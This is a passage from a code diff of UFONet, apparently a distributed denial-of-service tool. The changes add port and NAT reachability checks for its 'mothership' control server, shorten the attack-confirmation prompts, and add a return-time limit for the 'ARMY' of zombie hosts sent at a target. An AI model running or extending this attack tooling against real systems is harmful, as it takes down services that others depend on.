+                if result == 0 or result == 110: # black magic
+                    print("[Info] [AI] [Control] Local port: YES | Mothership accesible from -private- IP: http://0.0.0.0:8080")
+                else:
+                    print("[Info] [AI] [Control] Local port: NO | Something goes wrong with your port: 8080")
+                    head_check_here = False
+            except Exception:
+                print("[Error] [AI] [Control] Local port: NO | Something wrong checking for open ports...")
+                if DEBUG == True:
+                    traceback.print_exc()
+                head_check_here = False
+            self.external = True
+            try: # check mothership from public ip / NAT using HEAD request
+                try:
+                    req = urllib.request.Request(str(self.pub_ip+":8080"), method="HEAD")
+                    reply = urllib.request.urlopen(req)
+                except Exception:
+                    reply = None
+                if reply:
+                    print("[Info] [AI] [Control] From OTHERS: YES -> [Mothership OK!] -> ["+str(self.pub_ip)+":8080]")
+                else:
+                    print("\n[Error] [AI] [Control] From OTHERS: NO -> [Cannot connect!] -> [NAT is failing!]")
+                    head_check_external = False
+                    head_check_here = False # stop attack if not public IP available
+            except Exception:
+                print("[Error] [AI] [Control] From OTHERS: NO -> [Check failed!]")
+                head_check_here = False # stop attack if not public IP available
+                head_check_external = False
+                if DEBUG == True:
+                    traceback.print_exc()
+            self.external = False
         return head_check_here, head_check_external
 
     def injection(self, target, zombies, head_check = True):
@@ -6471,17 +3472,11 @@ class UFONet(object):
         head_check_here, head_check_external = self.starting_target_check(target, head_check)
         # ask user to confirm the attack
         if head_check_here == True or head_check_external == True:
-            if not self.options.forceyes: 
+            if not self.options.forceyes:
                 if not options.attackme:
-                    if not options.disablehead:
-                        start_reply = input("\n[AI] Target is ONLINE!. Do you want to start an attack? (y/N)\n")
-                    else:
-                        start_reply = input("[AI] Do you want to start an attack, directly? (y/N)\n")
+                    start_reply = input("\n[AI] Do you want to start an attack? (y/N)\n")
                 else:
-                    if not options.disablehead:
-                        start_reply = input("\n[AI] Mothership is READY!. Do you want to start an attack 'against yourself'? (y/N)\n")
-                    else:
-                        start_reply = input("[AI] Do you want to start an attack 'against yourself', directly? (y/N)\n")
+                    start_reply = input("\n[AI] Mothership is READY!. Do you want to start an attack 'against yourself'? (y/N)\n")
             else:
                 start_reply = "Y"
             if start_reply == "y" or start_reply == "Y":
@@ -6541,7 +3536,22 @@ class UFONet(object):
                             if self.options.verbose:
                                 print("[Info] [AI] [Control] All [Zombies] have returned for this round... -> [Waiting!]")
                             self.send_extra_zombies() # send [ARMY]
+                            army_lock = 0
+                            if self.options.expire: # set return timing for [ARMY]
+                                try:
+                                    army_arrival = int(self.options.expire)
+                                except:
+                                    army_arrival = self.expire_timing
+                            else:
+                                army_arrival = self.expire_timing
+                            if army_arrival < 1:
+                                army_arrival = self.expire_timing
                             while self.extra_zombies_lock == True:
+                                army_lock = army_lock + 1
+                                if army_lock > army_arrival:
+                                    if self.options.verbose:
+                                        print("[Info] [AI] [Control] Return time set [~"+str(army_arrival)+"] for [ARMY] is over! -> [Expiring!]")
+                                    break
                                 time.sleep(1) # wait for [ARMY] to return
                             if self.options.verbose:
                                 print("\n" + '='*42)
